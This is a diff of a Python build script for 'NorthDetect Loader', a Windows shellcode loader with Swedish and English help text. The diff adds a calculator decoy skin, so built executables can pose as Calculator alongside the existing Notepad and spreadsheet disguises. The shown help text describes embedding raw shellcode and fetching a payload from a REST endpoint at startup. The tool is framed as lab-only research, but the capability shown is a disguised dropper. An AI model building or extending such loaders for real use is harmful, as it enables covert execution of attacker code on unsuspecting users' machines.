@@ -42,13 +42,18 @@ SKINS = {
         "description": "Kalkylark",
         "define": "DECOY_SKIN_SHEET",
     },
+    "calc": {
+        "label": "Kalkylator",
+        "description": "Kalkylator",
+        "define": "DECOY_SKIN_CALC",
+    },
 }
 
 # Ikonen som följer med varje skal. Windows visar den i fönstret, i Aktivitetsfältet
 # och i Utforskaren.
 DEFAULT_ICONS = {skin: SRC / "icons" / f"{skin}.ico" for skin in SKINS}
 
-DEFAULT_NAMES = {"notes": "Anteckningar.exe", "sheet": "Kalkylark.exe"}
+DEFAULT_NAMES = {"notes": "Anteckningar.exe", "sheet": "Kalkylark.exe", "calc": "Kalkylator.exe"}
 
 NAME_PATTERN = re.compile(r"^[A-Za-z0-9][A-Za-z0-9 _-]{0,39}$")
 RESERVED_NAMES = {"con", "prn", "aux", "nul", "com1", "com2", "com3", "com4", "com5",
@@ -345,10 +350,11 @@ TEXT = {
         "tagline": "Windows loader - isolated lab only",
         "narrow": "isolated lab only",
         "about": "NorthDetect Loader is a loader for education, security research and lab testing "
-                 "with written permission. It builds a harmless demonstration program that opens "
-                 "Calculator and nothing else. In an isolated lab, --payload gives a payload of "
-                 "your own, and --endpoint makes the program fetch one from a REST endpoint that "
-                 "answers with JSON, when it starts.",
+                 "with written permission. It builds a harmless demonstration program with a working "
+                 "window: a notepad, a spreadsheet or a calculator. The demo payload opens Calculator "
+                 "and nothing else. In an isolated lab, --payload gives a payload of your own, and "
+                 "--endpoint makes the program fetch one from a REST endpoint that answers with "
+                 "JSON, when it starts.",
         "skin": "which program the window looks like (default: notes)",
         "out": "path of the program to build (default: the program's name in the current folder)",
         "payload": "raw shellcode in a .bin file, for an isolated lab only. Without it the demo "
@@ -364,6 +370,7 @@ TEXT = {
         "examples": "examples:\n"
                     "  python build_loader.py --skin notes --out dist/Anteckningar.exe   # the notepad\n"
                     "  python build_loader.py --skin sheet --reference --out dist/Kalkylark-reference.exe\n"
+                    "  python build_loader.py --skin calc --reference --out dist/Kalkylator-reference.exe   # the calculator\n"
                     "  python build_loader.py --payload egen.bin --out dist/Egen.exe   # lab only: a payload of your own\n"
                     "  python build_loader.py --endpoint http://localhost:8000/payload --out Egen.exe   # endpoint.txt next to the program is read first\n"
                     "  python build_loader.py                                          # the window",
@@ -376,7 +383,8 @@ TEXT = {
         "narrow": "endast isolerad labb",
         "about": "NorthDetect Loader är en loader för utbildning, säkerhetsforskning och "
                  "labbtester med skriftligt tillstånd. Den bygger ett ofarligt "
-                 "demonstrationsprogram som öppnar Kalkylatorn och gör ingenting annat. I en "
+                 "demonstrationsprogram med ett fungerande fönster: anteckningar, ett kalkylark "
+                 "eller en kalkylator. Demolasten öppnar Kalkylatorn och gör ingenting annat. I en "
                  "isolerad labb kan --payload ge en egen last, och --endpoint låta programmet "
                  "hämta den från en REST-endpoint som svarar med JSON, när det startar.",
         "skin": "vilket program fönstret ska se ut som (standard: notes)",
@@ -394,6 +402,7 @@ TEXT = {
         "examples": "exempel:\n"
                     "  python build_loader.py --skin notes --out dist/Anteckningar.exe   # anteckningar\n"
                     "  python build_loader.py --skin sheet --reference --out dist/Kalkylark-reference.exe\n"
+                    "  python build_loader.py --skin calc --reference --out dist/Kalkylator-reference.exe   # kalkylatorn\n"
                     "  python build_loader.py --payload egen.bin --out dist/Egen.exe   # endast labb: en egen last\n"
                     "  python build_loader.py --endpoint http://localhost:8000/payload --out Egen.exe   # endpoint.txt bredvid programmet läses först\n"
                     "  python build_loader.py                                          # fönstret",
@@ -540,7 +549,8 @@ def report_built(path: Path, language: str = "en") -> None:
 
 
 ENDPOINT_URL = "http://127.0.0.1:8000/payload"  # referensendpointens standardadress (endpoint_server.py)
-ENDPOINT_NAME = "Anteckningar-endpoint.exe"      # programmet i paketet som hämtar sin last där
+ENDPOINT_SKIN = "calc"                          # paketets program är kalkylatorn
+ENDPOINT_NAME = "Kalkylator-endpoint.exe"      # programmet i paketet som hämtar sin last där
 ENDPOINT_FILE = "endpoint.txt"                  # filen bredvid programmet med adressen, en rad
 ENDPOINT_TEXT = ENDPOINT_URL + "\n"             # paketets innehåll i den filen
 ENDPOINT_PATTERN = re.compile(r"^[\x21-\x7e]+$")  # ASCII och inga blanksteg
